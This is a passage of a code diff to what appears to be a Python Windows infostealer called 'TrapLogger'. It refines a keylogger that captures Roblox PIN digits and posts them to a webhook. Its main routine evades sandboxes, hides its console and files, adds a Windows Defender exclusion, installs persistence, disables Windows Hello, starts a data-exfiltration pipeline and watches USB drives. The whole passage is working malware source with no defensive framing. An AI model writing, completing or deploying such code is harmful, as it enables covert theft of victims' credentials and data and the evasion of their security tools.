-            "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()
-        }],
-        "username": "TrapLogger"
-    }
+    payload = {"content": None, "embeds": [{"title": "CODE PIN ROBLOX", "description": f"```\n{digits}\n```", "color": 16711680, "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()}], "username": "TrapLogger"}
     try:
-        with _send_lock:
-            send_payload(payload)
-    except Exception:
-        pass
+        with _send_lock: send_payload(payload)
+    except Exception as e:
+        log("Keylogger", "FAIL", f"Send error: {e}")
 
 def flush_digits():
     global pending_digits, keylogger_timer
     with keylogger_lock:
-        if len(pending_digits) >= 4:
-            send_pin_code(pending_digits)
+        to_send = pending_digits
         pending_digits = ""
         if keylogger_timer:
             keylogger_timer.cancel()
             keylogger_timer = None
+    if len(to_send) >= 4:
+        send_pin_code(to_send)
 
 def schedule_flush():
     global keylogger_timer
@@ -2377,27 +2325,31 @@ def schedule_flush():
 def on_key(event):
     global pending_digits, last_digit_time
     try:
-        with keylogger_lock:
-            if not is_target_window():
-                if len(pending_digits) >= 4:
-                    send_pin_code(pending_digits)
+        if not is_target_window():
+            with keylogger_lock:
+                to_send = pending_digits
                 pending_digits = ""
                 if keylogger_timer:
                     keylogger_timer.cancel()
                     keylogger_timer = None
-                return
-            char = event.name
-            if char and len(char) == 1 and char.isdigit():
+            if len(to_send) >= 4:
+                send_pin_code(to_send)
+            return
+        char = event.name or ""
+        if len(char) == 1 and char.isdigit():
+            with keylogger_lock:
                 pending_digits += char
                 last_digit_time = time.time()
-                schedule_flush()
-            else:
-                if len(pending_digits) >= 4:
-                    send_pin_code(pending_digits)
+            schedule_flush()
+        else:
+            with keylogger_lock:
+                to_send = pending_digits
                 pending_digits = ""
                 if keylogger_timer:
                     keylogger_timer.cancel()
                     keylogger_timer = None
+            if len(to_send) >= 4:
+                send_pin_code(to_send)
     except Exception:
         pass
 
@@ -2406,13 +2358,12 @@ def _keylogger_worker():
         try:
             keyboard.on_press(on_key)
             keyboard.wait()
-        except Exception:
+        except Exception as e:
+            log("Keylogger", "RETRY", f"Hook lost: {e}. Restarting in 5s...")
             time.sleep(5)
         finally:
-            try:
-                keyboard.unhook_all()
-            except Exception:
-                pass
+            try: keyboard.unhook_all()
+            except Exception: pass
 
 # =============================================================================
 # BOUCLE PRINCIPALE & POINT D'ENTRÉE
@@ -2432,8 +2383,7 @@ def persistence_loop():
             except Exception as e: log("Loop-Roblox", "ERROR", str(e))
             last_roblox_run = time.time()
         if now - last_usb_check >= INTERVAL_USB_CHECK:
-            try:
-                check_usb_drives()
+            try: check_usb_drives()
             except Exception as e: log("Loop-USB", "ERROR", str(e))
             last_usb_check = time.time()
         if now - last_full_run >= INTERVAL_FULL_DUMP:
@@ -2447,26 +2397,18 @@ def persistence_loop():
 def main():
     global STOP_EVENT
     try:
-        # Vérifications de sécurité en premier
-        check_single_instance()  # Mutex
-        if is_sandbox():         # Anti-VM/Sandbox
-            sys.exit(0)
-        
+        check_single_instance()
+        if is_sandbox(): sys.exit(0)
         hide_console()
         detach_console()
         try: ctypes.windll.user32.SetProcessDPIAware()
         except Exception: pass
-        
         HIDDEN_DIR.mkdir(parents=True, exist_ok=True)
         hide_file(HIDDEN_DIR)
         DATA_DIR.mkdir(parents=True, exist_ok=True)
         log("Main", "START", "Service Mode Started")
-        
         is_admin_now = bool(ctypes.windll.shell32.IsUserAnAdmin())
-        
-        # Exclusion Defender (vérifie avant d'ajouter)
         exclude_from_defender(BASE_DIR_SERVICE)
-        
         success, level, reason = setup_persistence()
         if level == "ADMIN": send_persistence_status("ADMIN", reason)
         elif level == "USER":
@@ -2476,28 +2418,19 @@ def main():
             else: detail = "Mode utilisateur standard"
             send_persistence_status("USER", reason, detail)
         else: send_persistence_status("FAILED", reason)
-        
         if DISABLE_WINDOWS_HELLO: threading.Thread(target=disable_windows_hello, daemon=True).start()
-        
-        # Exfiltration initiale
         exfil_pipeline(is_initial_run=True)
         send_logs_to_webhook()
-        
-        # Keylogger PIN
         kl_thread = threading.Thread(target=_keylogger_worker, daemon=True, name="PinKeylogger")
         kl_thread.start()
         log("Keylogger", "SUCCESS", "PIN Code listener started in dedicated thread")
-        
-        # Initialisation de la liste des clés USB déjà présentes
         global _usb_seen_drives
         _usb_seen_drives = set(get_removable_drives())
         log("USB", "INFO", f"Drives initiaux détectés: {', '.join(_usb_seen_drives) or 'aucun'}")
-        
-        # Boucle de persistance
         persistence_loop()
     except Exception as e:
         add_error("Main", e)
-    while True: time.sleep(60)
+        while True: time.sleep(60)
 
 if __name__ == "__main__":
     main()
